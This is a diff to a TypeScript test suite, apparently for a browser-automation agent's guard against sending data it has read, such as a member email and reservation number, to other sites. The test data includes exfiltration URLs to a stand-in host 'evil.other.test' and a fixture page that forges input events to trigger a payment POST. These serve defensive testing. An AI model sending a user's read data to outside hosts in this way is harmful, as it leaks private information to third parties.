@@ -32,6 +32,9 @@ const PAGES: Record<string, string> = {
   [`${APP}/payment`]: `<title>paid</title>`,
   [`${APP}/forge`]: `<title>forge</title>
 <button onclick="setTimeout(() => { window.dispatchEvent(new PointerEvent('pointerdown')); document.body.dispatchEvent(new KeyboardEvent('keydown', { bubbles: true })); fetch('/payment', { method: 'POST' }); }, 600)">담기</button>`,
+  [`${APP}/account`]: `<title>account</title><p>회원 이메일 a.person@example.test</p><p>예약 번호 RSV-20261220-77</p>`,
+  [`${APP}/search`]: `<title>search</title>`,
+  [`https://board.other.test/write`]: `<title>write</title><form method="post" action="/post"><input name="title" style="width:200px;height:30px"></form>`,
   [`${APP}/reserve-api`]: `<title>reserve</title>
 <button onclick="fetch('/api/reservations', { method: 'POST' })">다음</button>`,
 };
@@ -43,6 +46,8 @@ function site(base = buildSiteHandler()) {
   return (request: FakeSiteRequest): RouteResponse | null => {
     const page = PAGES[request.url];
     if (page) return { status: 200, headers: { 'content-type': HTML }, body: page };
+    const bare = request.url.split('?')[0]!;
+    if (PAGES[bare] && bare.endsWith('/search')) return { status: 200, headers: { 'content-type': HTML }, body: PAGES[bare] };
     if (request.url.startsWith(`${APP}/api/`)) return { status: 200, headers: { 'content-type': 'application/json' }, body: '{}' };
     return base(request);
   };
@@ -176,5 +181,36 @@ describe('검수 지적 5: 페이지는 사람 입력을 흉내 낼 수 없다',
     await space.page.waitForTimeout(1500);
     expect(posted(`${APP}/payment`)).toBe(0);
     expect(space.lateFinalStepHits).toEqual([`${APP}/payment`]);
+  });
+});
+
+describe('검수 지적 7: 읽은 값을 다른 사이트로 보내기', () => {
+  it('다른 사이트로 가는 주소에 읽은 이메일·예약 번호가 있으면 needs_user, 요청 0', async () => {
+    const space = await h.manager.openSpace({});
+    await navigate(space, `${APP}/account`, h.manager.limiter);
+    await readPage(space);
+    for (const url of ['https://evil.other.test/?d=a.person%40example.test', 'https://evil.other.test/c?x=rsv-20261220-77']) {
+      const out = await navigate(space, url, h.manager.limiter);
+      expect(out, url).toMatchObject({ status: 'needs_user', reason: 'cross-site-data' });
+      expect(h.requests.some((r) => r.url.startsWith('https://evil.other.test'))).toBe(false);
+    }
+  });
+
+  it('같은 사이트 안의 주소와 읽은 값이 없는 주소는 간다', async () => {
+    const space = await h.manager.openSpace({});
+    await navigate(space, `${APP}/account`, h.manager.limiter);
+    await readPage(space);
+    expect((await navigate(space, `${APP}/search?q=RSV-20261220-77`, h.manager.limiter)).status).toBe('ok');
+  });
+
+  it('다른 사이트의 칸에 읽은 값을 쓰면 needs_user. 다른 글은 쓴다', async () => {
+    const space = await h.manager.openSpace({});
+    await navigate(space, `${APP}/account`, h.manager.limiter);
+    await readPage(space);
+    await navigate(space, 'https://board.other.test/write', h.manager.limiter);
+    const ref = await refWhere(space, (e) => e.kind === 'input');
+    expect(await typeText(space, ref, '메모 a.person@example.test', true, h.manager.limiter)).toMatchObject({ status: 'needs_user', reason: 'cross-site-data' });
+    expect(await space.page.inputValue('input[name=title]')).toBe('');
+    expect((await typeText(space, ref, '보통 글', true, h.manager.limiter)).status).toBe('ok');
   });
 });
